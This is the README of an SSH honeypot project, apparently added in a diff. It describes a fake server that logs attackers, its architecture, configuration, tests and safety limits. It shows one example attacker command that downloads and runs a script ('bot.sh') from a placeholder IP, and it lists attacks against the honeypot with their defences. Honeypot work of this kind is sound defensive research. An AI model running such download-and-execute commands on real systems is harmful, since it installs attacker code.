@@ -1,0 +1,120 @@
+# Mirage
+
+**An SSH honeypot: a fake server that lets attackers in and writes down everything they do.**
+
+Any password works. The attacker gets a convincing Ubuntu database server with files, processes, users
+and a half-forgotten config with a database password. None of it exists: no command is ever executed,
+nothing is ever downloaded, and every step lands in a log.
+
+```
+root@prod-db-01:~# cd /tmp && wget http://198.51.100.7/bot.sh; chmod +x bot.sh; ./bot.sh
+Connecting to 198.51.100.7:80... connected.
+HTTP request sent, awaiting response... 200 OK
+...
+‘bot.sh’ saved [106734/106734]
+```
+
+What we get from it:
+
+```json
+{"ts": "...", "session": "07b8...", "event": "login", "username": "root", "password": "hunter2"}
+{"ts": "...", "session": "07b8...", "event": "download", "command": "wget", "url": "http://198.51.100.7/bot.sh"}
+```
+
+## Quick start
+
+Requires Python 3.11+.
+
+```bash
+./start.sh                       # light mode, about 50 MB of memory
+ssh root@localhost -p 2222       # in another terminal, any password works
+
+python tools/replay.py           # list of sessions
+python tools/replay.py 07b8d8be  # everything one attacker did
+```
+
+## How it works
+
+```
+attacker ──SSH──▶ server.py      accepts any login, records address, client and password
+                     │
+                  shell.py       joins commands like bash: | && || ; > 2>&1 $(...)
+                     ├─ parser.py     cuts the line into commands
+                     ├─ commands/     86 commands answered by our own code
+                     ├─ vfs.py        the fake disk, in memory, a new copy for every session
+                     └─ llm.py        optional: a local model answers unknown commands
+                     │
+                  data/logs/*.jsonl
+```
+
+**One story.** All facts about the machine live in `machine.py`. `free`, `df`, `ps`, `/proc/meminfo` and the
+welcome text read the same numbers, because a contradiction is how people recognise a honeypot.
+
+**The LLM is optional.** The first version let a language model invent every answer. It was slow, needed several
+GB of memory and contradicted itself: `mkdir` printed text, file counts changed. Now code answers everything it
+can, and the model is only asked about commands the code does not know:
+
+```bash
+./start.sh ai     # uses Ollama with qwen2.5:7b, or any OpenAI-compatible API (see below)
+```
+
+## Defending the honeypot itself
+
+The attacker controls every character we read, so the honeypot is a target too.
+
+| Attack | Defence |
+|---|---|
+| Use it as a proxy to attack others | port forwarding, sftp, scp and agent forwarding are refused |
+| Make it download malware or ask a hostile DNS server | `wget`, `curl` and `ping` never touch the network |
+| Freeze it with a regular expression (ReDoS) | `grep` patterns never reach Python's `re`, see `_line_test` in `commands/text.py` |
+| Freeze it with a script that starts itself | 200 steps and 6 levels per line |
+| Fill the memory or the real disk | limits for files, sessions, output and the daily log |
+| Attack the person who reads the log | `replay.py` prints escape codes as text |
+| Spot it with `busybox MIRAI` | answers `MIRAI: applet not found`, as a real busybox does |
+
+## Tests
+
+```bash
+pip install -r requirements-dev.txt
+pytest --cov=mirage
+```
+
+They include real SSH connections, 3000 random command lines, and attempts to hang or fill the server.
+
+## Configuration
+
+| Variable | Default | Meaning |
+|---|---|---|
+| `MIRAGE_HOST` | `127.0.0.1` | listen address (`0.0.0.0` = open to the network) |
+| `MIRAGE_PORT` | `2222` | listen port |
+| `MIRAGE_HOSTNAME` | `prod-db-01` | fake hostname |
+| `MIRAGE_DATA_DIR` | `data` | logs and the host key |
+| `MIRAGE_IDLE_TIMEOUT` | `300` | seconds before a silent session is closed |
+| `MIRAGE_LLM` | `0` | `1` = ask the LLM about unknown commands |
+| `MIRAGE_LLM_URL` | Ollama on localhost | OpenAI-compatible `/chat/completions` URL |
+| `MIRAGE_LLM_MODEL` | `qwen2.5:7b` | model name |
+| `MIRAGE_LLM_API_KEY` | empty | API key, if the backend needs one |
+
+## Known limits
+
+- Loops, conditions, functions, `$((...))` and `<<EOF` are logged but not understood: they print nothing.
+- Interactive programs (`vim`, `top`, `mysql`) do not open.
+- A "downloaded" file has a size but no contents, so reading it gives `Input/output error`.
+- Any password works at the first try, which a careful human may find suspicious.
+
+## Roadmap
+
+- [x] Fake SSH server, JSONL logs, replay tool
+- [x] Fake disk and commands in code, optional LLM
+- [x] Limits against abuse, tests
+- [ ] Dashboard: top passwords, commands and download links
+- [ ] Run it on an isolated cloud VM and write up what real attackers did
+
+## Safety
+
+Put the public version only on an isolated, disposable VM, never on a machine that holds anything you care about.
+The logs contain IP addresses and passwords that people typed. Do not publish them as they are.
+
+## License
+
+[MIT](LICENSE)
